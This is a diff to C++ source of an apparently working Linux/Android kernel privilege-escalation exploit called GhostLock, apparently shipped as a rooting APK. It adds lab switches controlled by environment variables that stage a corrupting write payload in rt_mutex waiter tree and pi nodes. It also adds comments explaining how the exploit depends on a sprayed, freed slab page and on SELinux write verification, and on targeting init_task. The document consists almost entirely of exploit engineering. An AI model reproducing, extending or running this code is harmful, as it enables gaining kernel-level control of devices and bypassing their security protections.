@@ -465,6 +465,20 @@ namespace ghostlock::route {
             }
         }
 
+        /* Page dependence, for the record (measured 2026-12-02):
+         * This route's store is the [7] erase of the stack waiter's tree
+         * entry, so the lock's page supplies only a known, writable address.
+         * Its content matters only for the walk's safety ([6]'s BUG_ON reads
+         * lock->waiters.rb_leftmost; [9] reads lock->owner) and for the page
+         * waiter's pi node, which only the carrier insert's parking shape uses
+         * ([11]). The SELinux W1 verify therefore proves the WRITE, not page
+         * delivery: a page that was never reclaimed can verify as long as its
+         * foreign leftmost is benign. With an anchor this route needs no page
+         * at all; without one it still needs the spray, but only for the
+         * leaked address/value source -- the payload need not be delivered.
+         * The carrier insert is the only consumer of the page's CONTENTS; its
+         * delivery (SLUB discard of the freed mm slab) is retuned in
+         * util.cpp prepare_ctxs()/prepare_kernel_page(). */
         /* The tree entry is the write vehicle, and its stamp comes from the
          * same helper the compact encoder uses so the two cannot drift:
          *   pointer layouts -> {pc = value, right = 0, left = target}: the
@@ -517,13 +531,35 @@ namespace ghostlock::route {
              * reaching W2 attempt 1). Word->value mapping transcribed from the
              * session record and verified against the shipped
              * GhostLock-K-rootnull.apk binary. */
+            /* Lab lever (2026-12-02, QEMU): the "tree-entry parking" shape —
+             * the compact branch's comment block, tested as-is. The stack tree
+             * entry becomes an all-zero childless parking node, so the dequeue's
+             * erase takes its parent == NULL arm and clears the lock's waiter
+             * root; the payload stays armed on the page waiter's pi node
+             * (util.cpp), which the walk can then reach with the root NULL.
+             * Diagnostic; never set by the product. */
+            /* Gated to the page-forced route: W1's page-free write *is* the
+             * tree-entry stamp, so a global lever would zero W1's write too.
+             * Only the carrier insert (arm_page_route) takes the parking
+             * shape. Diagnostic; never set by the product. */
+            const bool tree_park = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_TREE_PARK");
+                return v != nullptr && v[0] == '1' &&
+                       support::page_route_forced();
+            }();
+            const bool pi_payload = [] {
+                const char *v = getenv("GHOSTLOCK_LAB_PI_PAYLOAD");
+                return v != nullptr && v[0] == '1';
+            }();
             const memory::WaiterTreeStamp stamp =
-                    memory::waiter_tree_stamp(stamp_layout);
-            pr_info("[route] tree stamp pc=0x%llx right=0x%llx left=0x%llx target=0x%llx\n",
+                    tree_park ? memory::WaiterTreeStamp{}
+                              : memory::waiter_tree_stamp(stamp_layout);
+            pr_info("[route] tree stamp pc=0x%llx right=0x%llx left=0x%llx target=0x%llx%s\n",
                     static_cast<unsigned long long>(stamp.pc),
                     static_cast<unsigned long long>(stamp.right),
                     static_cast<unsigned long long>(stamp.left),
-                    static_cast<unsigned long long>(request->target));
+                    static_cast<unsigned long long>(request->target),
+                    tree_park ? " park=1" : "");
 
             struct pselect_waiter_word words[] = {
                 {2, stamp.pc, "tree_pc"},
@@ -532,9 +568,9 @@ namespace ghostlock::route {
                 /* PI side parks: build N carried the payload here instead (the
              * rt_mutex_dequeue_pi erase) and wrote nothing — see the note above.
              * Zeroes keep the pi node out of every erase and every descent. */
-                {5, 0, "pi_pc"},
-                {6, 0, "pi_right"},
-                {7, 0, "pi_left"},
+                {5, pi_payload ? stamp.pc : 0, "pi_pc"},
+                {6, pi_payload ? stamp.right : 0, "pi_right"},
+                {7, pi_payload ? stamp.left : 0, "pi_left"},
                 {8, ghostlock::profile::slide_init_task(), "task"},
                 {9, lock_word, "lock"},
                 /* waiter+0x40 is `int prio` on 5.10; 5.15/6.1 put `unsigned int
@@ -777,7 +813,8 @@ namespace ghostlock::route::select_stack {
              * below are the next syscalls to run over it, and a consumer
              * sched_setattr walking this thread's pi_blocked_on would read
              * whatever they leave. Clear the pointer first. */
-            if (route::route_needs_ghost_disarm(session::g_exploit_session.profile)) {
+            if (!support::lab_skip_disarm() &&
+                route::route_needs_ghost_disarm(session::g_exploit_session.profile)) {
                 int32_t disarm_errno = 0;
                 (void) support::ghost_disarm("attempt", &disarm_errno);
             }
